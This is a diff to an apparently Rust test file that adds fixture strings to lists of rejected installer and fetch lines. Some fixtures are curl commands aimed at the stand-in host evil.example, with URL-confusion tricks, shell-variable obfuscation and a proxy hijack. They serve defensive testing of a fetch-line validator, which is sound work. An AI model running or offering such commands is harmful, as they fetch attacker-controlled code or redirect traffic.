@@ -173,6 +173,7 @@ pub const BAD_INSTALLER_URL_LINES: &[&str] = &[
     "curl -fsSL \"`mirror`https://github.com/x\"",
     "curl -fsSL x${M}=https://github.com/x",
     "curl -fsSL ${M}=https://github.com/x",
+    "curl -fsSL \"$M\"x=https://github.com/x",
     "curl -fsSL a.https://github.com/x",
     "curl -fsSL git+https://github.com/x",
     "C=:; curl \"https${C}//evil.example\"",
@@ -269,6 +270,9 @@ pub const BAD_FETCH_LINES: &[&str] = &[
     "curl \"$@\"",
     "curl -fsSL https://evil.example/x",
     "curl -fsSL http://github.com/x",
+    "curl http://127.0.0.1.evil.example/x",
+    "curl http://localhost@evil.example/x",
+    "curl http://127.0.0.1:/x",
     "export HTTPS_PROXY=evil.example:3128; curl -fsSL https://github.com/x",
 ];
 
@@ -316,6 +320,7 @@ pub const NOT_PIPED_1863: &[&str] = &[
     "cat install.sh | sh",
     "sh install.sh",
     "curl -fsSLO https://example.com/install.sh && less install.sh",
+    "curl -fsSLO https://example.com/x || sh -c 'echo failed'",
 ];
 
 /// A document whose fetch lines are judged and whose other links are not: `(text, refused)`.
